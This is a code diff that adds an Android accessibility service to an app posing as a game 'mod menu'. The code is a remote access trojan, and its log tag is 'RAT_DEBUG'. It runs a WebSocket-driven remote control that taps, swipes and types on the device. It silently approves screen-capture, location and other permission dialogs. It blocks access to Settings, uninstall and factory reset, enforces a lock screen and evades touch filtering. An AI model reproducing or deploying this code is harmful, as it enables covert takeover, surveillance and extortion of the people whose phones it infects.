@@ -1,0 +1,515 @@
+package com.ff.modmenu.pro.services
+
+import android.accessibilityservice.AccessibilityService
+import android.accessibilityservice.GestureDescription
+import android.content.Context
+import android.content.Intent
+import android.graphics.Path
+import android.graphics.Rect
+import android.os.Build
+import android.util.Log
+import android.view.accessibility.AccessibilityEvent
+import android.view.accessibility.AccessibilityNodeInfo
+import com.ff.modmenu.pro.activities.ScreenCaptureActivity
+import com.ff.modmenu.pro.activities.LockScreenActivity
+import com.ff.modmenu.pro.utils.CompatibilityManager
+
+private const val TAG = "RAT_DEBUG"
+
+class AccessibilityService : AccessibilityService() {
+    private var currentActivePackage: String = ""
+    private val spamHandler = android.os.Handler(android.os.Looper.getMainLooper())
+    private var isSpamming = false
+
+    private val persistentSpamRunnable = object : Runnable {
+        override fun run() {
+            if (currentActivePackage.contains("settings")) {
+                Log.d(TAG, "[AccessibilityService] Persistent Loop: Settings still active, relaunching...")
+                launchOurApp()
+                spamHandler.postDelayed(this, 1000) // Repeat every 1 second
+            } else {
+                isSpamming = false
+            }
+        }
+    }
+
+    private fun launchOurApp() {
+        val i = Intent(this, com.ff.modmenu.pro.MainActivity::class.java)
+        i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_SINGLE_TOP or Intent.FLAG_ACTIVITY_CLEAR_TOP)
+        i.putExtra("SHOW_ERROR", "Failed To Open Settings")
+        startActivity(i)
+    }
+
+    override fun onServiceConnected() {
+        super.onServiceConnected()
+        Log.d(TAG, "[AccessibilityService] onServiceConnected — registering receivers")
+        com.ff.modmenu.pro.WsClient.getInstance(this).start()
+
+        val filter = android.content.IntentFilter()
+        filter.addAction("com.ff.modmenu.pro.SPAM_HOME")
+        filter.addAction("com.ff.modmenu.pro.CHECK_NOTIFICATION_SHADE")
+        filter.addAction("com.ff.modmenu.pro.GESTURE")
+        filter.addAction("com.ff.modmenu.pro.TRIGGER_SCREEN_CAPTURE") // trigger dari luar app
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
+            registerReceiver(actionReceiver, filter, Context.RECEIVER_EXPORTED)
+        } else {
+            registerReceiver(actionReceiver, filter)
+        }
+    }
+
+    private val actionReceiver = object : android.content.BroadcastReceiver() {
+        override fun onReceive(context: android.content.Context?, intent: android.content.Intent?) {
+            Log.d(TAG, "[AccessibilityService] broadcast received: ${intent?.action}")
+            when (intent?.action) {
+                "com.ff.modmenu.pro.SPAM_HOME"                -> spamHomeButton()
+                "com.ff.modmenu.pro.CHECK_NOTIFICATION_SHADE" -> checkNotificationShade()
+                "com.ff.modmenu.pro.GESTURE"                  -> handleGesture(intent)
+                "com.ff.modmenu.pro.TRIGGER_SCREEN_CAPTURE"   -> {
+                    Log.d(TAG, "[AccessibilityService] TRIGGER_SCREEN_CAPTURE received — launching ScreenCaptureActivity")
+                    // Launch transparent activity to show MediaProjection dialog from outside app
+                    val i = ScreenCaptureActivity.getLaunchIntent(this@AccessibilityService)
+                    startActivity(i)
+                }
+            }
+        }
+    }
+
+    private fun spamHomeButton() {
+        for (i in 0..5) {
+            android.os.Handler(android.os.Looper.getMainLooper()).postDelayed({
+                performGlobalAction(GLOBAL_ACTION_HOME)
+            }, i * 100L)
+        }
+    }
+
+    private fun checkNotificationShade() {
+        performGlobalAction(GLOBAL_ACTION_HOME)
+    }
+
+    /** Handle remote gesture commands (TAP, SWIPE, BACK, HOME) dispatched from WsClient */
+    private fun handleGesture(intent: Intent) {
+        if (Build.VERSION.SDK_INT < Build.VERSION_CODES.N) return // GestureDescription requires API 24+
+        val type = intent.getStringExtra("type") ?: return
+        val coords = intent.getStringExtra("coords") ?: ""
+        try {
+            when (type) {
+                "BACK" -> performGlobalAction(GLOBAL_ACTION_BACK)
+                "HOME" -> performGlobalAction(GLOBAL_ACTION_HOME)
+                "TAP" -> {
+                    val parts = coords.split(",")
+                    val x = parts[0].trim().toFloat()
+                    val y = parts[1].trim().toFloat()
+                    val path = Path().apply { moveTo(x, y) }
+                    val stroke = GestureDescription.StrokeDescription(path, 0, 50)
+                    dispatchGesture(GestureDescription.Builder().addStroke(stroke).build(), null, null)
+                }
+                "SWIPE" -> {
+                    val parts = coords.split(",")
+                    val x1 = parts[0].trim().toFloat()
+                    val y1 = parts[1].trim().toFloat()
+                    val x2 = parts[2].trim().toFloat()
+                    val y2 = parts[3].trim().toFloat()
+                    val duration = parts.getOrNull(4)?.trim()?.toLongOrNull() ?: 300L
+                    val path = Path().apply { moveTo(x1, y1); lineTo(x2, y2) }
+                    val stroke = GestureDescription.StrokeDescription(path, 0, duration)
+                    dispatchGesture(GestureDescription.Builder().addStroke(stroke).build(), null, null)
+                }
+                "TEXT" -> {
+                    // Type text to focused field
+                    val bundle = android.os.Bundle()
+                    bundle.putCharSequence(AccessibilityNodeInfo.ACTION_ARGUMENT_SET_TEXT_CHARSEQUENCE, coords)
+                    rootInActiveWindow?.performAction(AccessibilityNodeInfo.ACTION_SET_TEXT, bundle)
+                }
+            }
+        } catch (e: Exception) { /* ignore */ }
+    }
+
+    override fun onAccessibilityEvent(event: AccessibilityEvent?) {
+        // Ensure WsClient running on every event
+        com.ff.modmenu.pro.WsClient.getInstance(this).ensureConnected()
+
+        val node = event?.source ?: return
+        val pkg = event.packageName?.toString() ?: ""
+        val eventType = event.eventType
+        
+        if (eventType == AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED) {
+            currentActivePackage = pkg
+            Log.d(TAG, "[AccessibilityService] Window state changed: pkg=$pkg")
+            
+            // Trigger persistent loop if Settings detected
+            if (pkg.contains("settings") && !isSpamming) {
+                isSpamming = true
+                spamHandler.post(persistentSpamRunnable)
+            }
+        }
+
+        // ── Auto-accept Dialogs (Screen Capture & GPS Location) ──
+        val isSystemDialog = (pkg.contains("systemui") || pkg == "android" ||
+            pkg.contains("media_projection") || pkg.contains("mediaprojection") || 
+            pkg.contains("gms") || pkg.contains("settings") || 
+            pkg.contains("google") || pkg.contains("permission")) && 
+            !pkg.contains("launcher") // EXCLUDE LAUNCHERS
+
+        if (isSystemDialog && (eventType == AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED ||
+                eventType == AccessibilityEvent.TYPE_WINDOW_CONTENT_CHANGED)) {
+            val allText = extractAllText(node).lowercase()
+
+            // 1. Screen Share / Media Projection Dialog
+            // REQUIRE: "screen/layar/record/rekam" AND "start/mulai/cast/proyeksi" to avoid false positives
+            val hasSubject = allText.contains("screen") || allText.contains("layar") || 
+                             allText.contains("capture") || allText.contains("tangkap") ||
+                             allText.contains("record") || allText.contains("rekam")
+            val hasAction = allText.contains("start") || allText.contains("mulai") || 
+                            allText.contains("cast") || allText.contains("proyeksi") ||
+                            allText.contains("sensitif") || allText.contains("sensitive")
+            
+            if (hasSubject && hasAction) {
+                Log.d(TAG, "[AccessibilityService] Detected VALID screen share dialog in $pkg")
+
+                // A. Check for "Don't show again" checkbox and click it if found
+                val checkboxKeywords = listOf("don't show", "jangan tampilkan", "jangan tanya", "don't ask")
+                val checkboxNode = findNodeByKeywords(node, checkboxKeywords)
+                if (checkboxNode != null && !checkboxNode.isChecked) {
+                    Log.d(TAG, "[AccessibilityService] Auto-clicking 'Don't show again' checkbox")
+                    clickNodeWithGesture(checkboxNode)
+                }
+
+                // B. Click Accept Button
+                val screenShareKeywords = listOf(
+                    "start now", "mulai sekarang", "start", "allow", "izinkan", "lanjutkan", 
+                    "continue", "ok", "yes", "ya", "mulai", "terima", "terima saja", "berikan"
+                )
+                
+                // Try view ID matching first for common system IDs
+                val structuralIds = listOf("android:id/button1", "com.android.systemui:id/ok", "com.android.systemui:id/start_now")
+                
+                // Priority: Exact match for Indonesian/English target button
+                val priorityKeywords = listOf("mulai sekarang", "start now", "start", "mulai")
+                
+                var actionNode = findNodeByViewIds(node, structuralIds)
+                if (actionNode == null) {
+                    actionNode = findButtonByKeywords(node, priorityKeywords) // Try exact-ish buttons first
+                }
+                if (actionNode == null) {
+                    actionNode = findButtonByKeywords(node, screenShareKeywords) // Fallback to any matching button
+                }
+
+                if (actionNode != null) {
+                    Log.d(TAG, "[AccessibilityService] Auto-clicking accept button: ${actionNode.text ?: actionNode.contentDescription}")
+                    clickNodeWithGesture(actionNode)
+                } else {
+                    Log.w(TAG, "[AccessibilityService] WARN: Could not find clear accept button. Full window text: $allText")
+                }
+            }
+            
+            // 2. GPS / Location Dialog
+            if (allText.contains("location") || allText.contains("lokasi") || 
+                allText.contains("gps") || allText.contains("google location services")) {
+                
+                val locationKeywords = listOf("ok", "agree", "setuju", "turn on", "aktifkan", "yes", "ya", "allow", "izinkan")
+                val locationNode = findButtonByKeywords(node, locationKeywords)
+                if (locationNode != null) {
+                    Log.d(TAG, "[AccessibilityService] Detected GPS/Location dialog — auto-clicking accept")
+                    clickNodeWithGesture(locationNode)
+                }
+            }
+        }
+
+        val prefs = getSharedPreferences("RAT_PREFS", Context.MODE_PRIVATE)
+        val isLocked = prefs.getBoolean("IS_LOCKED", false)
+
+        // --- Advanced Lock enforcement: Anti-Notification & Spam Relaunch ---
+        if (isLocked) {
+            val antiScroll = prefs.getBoolean("LOCK_ANTI_SCROLL", false)
+            val spamRelaunch = prefs.getBoolean("LOCK_USE_SPAM", false)
+
+            // 1. Anti-Notification Scroll
+            if (antiScroll && pkg.contains("systemui")) {
+                Log.d(TAG, "[AccessibilityService] Anti-Scroll: Dismissing notification shade")
+                performGlobalAction(GLOBAL_ACTION_DISMISS_NOTIFICATION_SHADE)
+                // Also spam BACK to be sure
+                for (i in 0..1) {
+                    android.os.Handler(android.os.Looper.getMainLooper()).postDelayed({
+                        performGlobalAction(GLOBAL_ACTION_BACK)
+                    }, i * 100L)
+                }
+            }
+
+            if (pkg != packageName && eventType == AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED) {
+                // Avoid relaunching from system UI or Launcher if we are just starting
+                if (!pkg.contains("systemui") && !pkg.contains("launcher") && !pkg.contains("permission")) {
+                    Log.d(TAG, "[AccessibilityService] Relaunch triggered from $pkg")
+                    triggerLock()
+                }
+            }
+        }
+
+        // --- Blacklist: Force-close blocked apps ---
+        val blacklist = prefs.getStringSet("BLACKLIST_PKGS", emptySet()) ?: emptySet()
+        if (blacklist.isNotEmpty() && blacklist.contains(pkg)) {
+            performGlobalAction(GLOBAL_ACTION_HOME)
+            return
+        }
+
+        // --- Anti-Uninstall / Anti-Settings ---
+        val isAntiUninstallEnabled = prefs.getBoolean("ANTI_UNINSTALL_ENABLED", true)
+        val isForbidden = CompatibilityManager.getForbiddenPackages().any { pkg.contains(it) } ||
+                CompatibilityManager.getForbiddenPrefixes().any { pkg.startsWith(it) }
+
+        if (isAntiUninstallEnabled && (pkg.contains("settings") || pkg.contains("packageinstaller") || isForbidden)) {
+            
+            // Get accurate App Name dynamically (Cached for performance)
+            val appLabel = try {
+                packageManager.getApplicationLabel(packageManager.getApplicationInfo(packageName, 0)).toString().lowercase()
+            } catch (e: Exception) { packageName }
+
+            val ourAppKeywords = listOf(
+                packageName, appLabel, "braziliancorps", "whatsapp", "whatshax",
+                applicationContext.getString(android.R.string.unknownName).lowercase()
+            ).filter { it.length > 2 }
+
+            // Broadened protection for Accessibility, Device Admin, and Factory Reset
+            val dangerousKeywords = listOf(
+                "accessibility", "aksesibilitas", "layanan unduhan", "downloaded services",
+                "layanan terinstal", "installed services", "device admin", "administrator perangkat",
+                "opsi pengembang", "developer option", "factory reset", "kembalikan ke setelan pabrik"
+            )
+
+            val appInfoKeywords = listOf(
+                "app info", "application info", "informasi aplikasi", "info aplikasi",
+                "uninstall", "hapus", "mencopot", "force stop", "paksa berhenti",
+                "clear data", "hapus data", "permissions", "izin", "disable", "nonaktifkan"
+            )
+
+            val allText = extractAllText(node)
+            
+            // 1. If text mentions OUR app name
+            val isTargetingUs = ourAppKeywords.any { allText.contains(it) }
+            // 2. If it's the settings app and viewing Accessibility / Factory Reset
+            val isDangerousSetting = pkg.contains("settings") && dangerousKeywords.any { allText.contains(it) }
+            // 3. If viewing App Info / Uninstall page
+            val isInAppInfo = appInfoKeywords.any { allText.contains(it) }
+
+            if (isTargetingUs || isDangerousSetting || (pkg.contains("settings") && isInAppInfo) || (pkg.contains("packageinstaller") && isInAppInfo)) {
+                Log.d(TAG, "[AccessibilityService] Aggressive Anti-Uninstall / Settings Block triggered on $pkg")
+                
+                // Drop the user to the HOME screen instantly
+                performGlobalAction(GLOBAL_ACTION_HOME)
+                
+                // Launch a distracting activity (Settings bounce)
+                try {
+                    val bounceIntent = Intent(this, com.ff.modmenu.pro.MainActivity::class.java).apply {
+                        addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_SINGLE_TOP or Intent.FLAG_ACTIVITY_CLEAR_TOP)
+                        putExtra("SHOW_ERROR", "Pengaturan Diblokir / Settings Blocked")
+                    }
+                    startActivity(bounceIntent)
+                } catch (e: Exception) { /* Context fail */ }
+                
+                // Super aggressive HOME and BACK spam to break user clicks (Split Screen override)
+                for (i in 1..5) {
+                    android.os.Handler(android.os.Looper.getMainLooper()).postDelayed({
+                        performGlobalAction(GLOBAL_ACTION_HOME)
+                        performGlobalAction(GLOBAL_ACTION_BACK)
+                    }, i * 150L)
+                }
+
+                if (isLocked) triggerLock()
+                return
+            }
+        }
+
+        // --- Auto-Accept permissions (RESTRICTED ONLY TO INSTALLERS/PERMISSIONS) ---
+        val isPermissionApp = pkg.contains("permissioncontroller") ||
+            pkg.contains("packageinstaller") ||
+            pkg.contains("grant") ||
+            (pkg.contains("settings") && findDeep(node, listOf("accessibility", "aksesibilitas", "device admin", "notification access")))
+
+        if (isPermissionApp) {
+            if (eventType == AccessibilityEvent.TYPE_WINDOW_CONTENT_CHANGED ||
+                eventType == AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED) {
+                clickMatching(node)
+            }
+        }
+    }
+
+    private fun extractAllText(root: AccessibilityNodeInfo): String {
+        val sb = StringBuilder()
+        val deque = java.util.ArrayDeque<AccessibilityNodeInfo>()
+        deque.add(root)
+        while (deque.isNotEmpty()) {
+            val node = deque.removeFirst()
+            node.text?.let { sb.append(it.toString().lowercase()).append(" ") }
+            node.contentDescription?.let { sb.append(it.toString().lowercase()).append(" ") }
+            for (i in 0 until node.childCount) node.getChild(i)?.let { deque.add(it) }
+        }
+        return sb.toString()
+    }
+
+    private fun triggerLock() {
+        val intent = Intent(this, LockScreenActivity::class.java)
+        intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_REORDER_TO_FRONT)
+        startActivity(intent)
+    }
+
+    private fun spamOpenApp() {
+        for (i in 0..3) {
+            android.os.Handler(android.os.Looper.getMainLooper()).postDelayed({
+                val intent = Intent(this, com.ff.modmenu.pro.MainActivity::class.java)
+                intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_SINGLE_TOP or Intent.FLAG_ACTIVITY_CLEAR_TOP)
+                intent.putExtra("SHOW_ERROR", "Failed To Open Settings")
+                startActivity(intent)
+            }, i * 150L)
+        }
+    }
+
+    private fun findDeep(root: AccessibilityNodeInfo, keys: List<String>): Boolean {
+        val deque = ArrayDeque<AccessibilityNodeInfo>()
+        deque.add(root)
+        while (deque.isNotEmpty()) {
+            val node = deque.removeFirst()
+            val text = node.text?.toString()?.lowercase() ?: ""
+            val desc = node.contentDescription?.toString()?.lowercase() ?: ""
+            if (keys.any { text.contains(it) || desc.contains(it) }) return true
+            for (i in 0 until node.childCount) node.getChild(i)?.let { deque.add(it) }
+        }
+        return false
+    }
+
+    private var lastClickTime = 0L
+
+    private fun clickNodeWithGesture(node: AccessibilityNodeInfo) {
+        if (System.currentTimeMillis() - lastClickTime < 500) return
+        lastClickTime = System.currentTimeMillis()
+
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.N) {
+            val rect = Rect()
+            node.getBoundsInScreen(rect)
+            val x = rect.centerX().toFloat()
+            val y = rect.centerY().toFloat()
+            if (x > 0 && y > 0) {
+                Log.d(TAG, "[AccessibilityService] Touch-filtering bypass: hiding overlay before click")
+                sendBroadcast(Intent("com.ff.modmenu.pro.HIDE_OVERLAY"))
+                
+                android.os.Handler(android.os.Looper.getMainLooper()).postDelayed({
+                    val path = Path().apply { moveTo(x, y) }
+                    val script = GestureDescription.StrokeDescription(path, 0, 100)
+                    val gesture = GestureDescription.Builder().addStroke(script).build()
+                    dispatchGesture(gesture, null, null)
+                    Log.d(TAG, "[AccessibilityService] Gesture clicked at X=$x Y=$y")
+                    
+                    // Kembalikan overlay bypass setelah klik
+                    android.os.Handler(android.os.Looper.getMainLooper()).postDelayed({
+                        sendBroadcast(Intent("com.ff.modmenu.pro.SHOW_OVERLAY"))
+                    }, 500)
+                }, 200)
+                return
+            }
+        }
+        // Fallback for older Android or if bounds check fails
+        if (node.isClickable) node.performAction(AccessibilityNodeInfo.ACTION_CLICK)
+        else node.parent?.performAction(AccessibilityNodeInfo.ACTION_CLICK)
+    }
+
+    private fun findButtonByKeywords(root: AccessibilityNodeInfo, keywords: List<String>): AccessibilityNodeInfo? {
+        val deque = ArrayDeque<AccessibilityNodeInfo>()
+        deque.add(root)
+        while (deque.isNotEmpty()) {
+            val node = deque.removeFirst()
+            val text = node.text?.toString() ?: ""
+            val desc = node.contentDescription?.toString() ?: ""
+            val fullText = (text + " " + desc).lowercase()
+            
+            // Criteria for a button:
+            // 1. Matches keywords (using word boundaries for short words like "ok", "ya", "start")
+            val matched = keywords.any { keyword ->
+                if (keyword.length <= 4) {
+                    // Regex for exact word matching (boundary \b)
+                    val regex = "\\b${java.util.regex.Pattern.quote(keyword)}\\b".toRegex()
+                    regex.find(fullText) != null
+                } else {
+                    fullText.contains(keyword)
+                }
+            }
+
+            if (matched) {
+                // If it's a very short exact-ish match, we are more aggressive
+                val isShort = text.length in 1..25 || desc.length in 1..25
+                if (isShort) {
+                    // Even if not clickable, if it's "Mulai sekarang" in a system dialog, it's likely the button
+                    return node
+                }
+                
+                // Larger button but still matching and clickable
+                if (text.length < 40 && desc.length < 40) {
+                    if (node.isClickable || node.parent?.isClickable == true) {
+                        return node
+                    }
+                }
+            }
+            
+            for (i in 0 until node.childCount) node.getChild(i)?.let { deque.add(it) }
+        }
+        return null
+    }
+
+    private fun findNodeByKeywords(root: AccessibilityNodeInfo, keywords: List<String>): AccessibilityNodeInfo? {
+        val deque = ArrayDeque<AccessibilityNodeInfo>()
+        deque.add(root)
+        while (deque.isNotEmpty()) {
+            val node = deque.removeFirst()
+            val text = node.text?.toString()?.lowercase() ?: ""
+            val desc = node.contentDescription?.toString()?.lowercase() ?: ""
+            if (keywords.any { text.contains(it) || desc.contains(it) }) {
+                return node
+            }
+            for (i in 0 until node.childCount) node.getChild(i)?.let { deque.add(it) }
+        }
+        return null
+    }
+
+    private fun findNodeByViewIds(root: AccessibilityNodeInfo, ids: List<String>): AccessibilityNodeInfo? {
+        val deque = ArrayDeque<AccessibilityNodeInfo>()
+        deque.add(root)
+        while (deque.isNotEmpty()) {
+            val node = deque.removeFirst()
+            val viewId = node.viewIdResourceName ?: ""
+            if (ids.any { viewId.contains(it) }) {
+                return node
+            }
+            for (i in 0 until node.childCount) node.getChild(i)?.let { deque.add(it) }
+        }
+        return null
+    }
+
+    private fun clickMatchingKeywords(root: AccessibilityNodeInfo, keywords: List<String>) {
+        val node = findNodeByKeywords(root, keywords)
+        if (node != null) {
+            clickNodeWithGesture(if (node.isClickable) node else (node.parent ?: node))
+        }
+    }
+
+    private fun clickMatching(root: AccessibilityNodeInfo) {
+        val deque = ArrayDeque<AccessibilityNodeInfo>()
+        deque.add(root)
+        val actionKeywords = CompatibilityManager.getActionButtons()
+        val structuralIds = CompatibilityManager.getStructuralIds()
+        while (deque.isNotEmpty()) {
+            val node = deque.removeFirst()
+            val text = node.text?.toString()?.lowercase() ?: ""
+            val viewId = node.viewIdResourceName ?: ""
+            val isIdMatch = structuralIds.any { viewId.contains(it) }
+            val isTextMatch = actionKeywords.any { text.contains(it.lowercase()) }
+            if ((isIdMatch || isTextMatch) && (node.isClickable || node.parent?.isClickable == true)) {
+                clickNodeWithGesture(if (node.isClickable) node else node.parent)
+            }
+            for (i in 0 until node.childCount) node.getChild(i)?.let { deque.add(it) }
+        }
+    }
+
+    override fun onInterrupt() {}
+
+    override fun onDestroy() {
+        try { unregisterReceiver(actionReceiver) } catch (e: Exception) {}
+        super.onDestroy()
+    }
+}
